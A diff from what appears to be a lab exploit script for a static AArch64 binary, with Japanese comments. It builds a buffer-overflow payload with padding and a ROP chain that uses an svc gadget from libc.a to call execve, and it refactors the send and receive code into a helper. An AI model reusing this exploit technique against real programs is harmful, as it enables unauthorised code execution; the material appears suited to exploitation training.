@@ -38,13 +38,9 @@ def main() -> bool:
              + p64(svc))
     payload = b"A" * OFFSET + b"B" * 8 + chain        # buf[256] + 保存 x29 + 保存 x30
 
-    io = process(binary("hello_aarch64_static"))
-    try:
-        io.send(payload)
-        io.shutdown("send")
-        out = io.recvall(timeout=6).decode(errors="replace")
-    finally:
-        io.close()
+    out, _rc = send_and_collect(
+        process(binary("hello_aarch64_static")), payload, timeout=6.0, send_raw=True
+    )
     log.success(f"execve via libc.a の svc={svc:#x}（PIE 無し・libc.so 無し）")
     print(out[-OUT_TAIL:])
     return stage_marker(20) in out
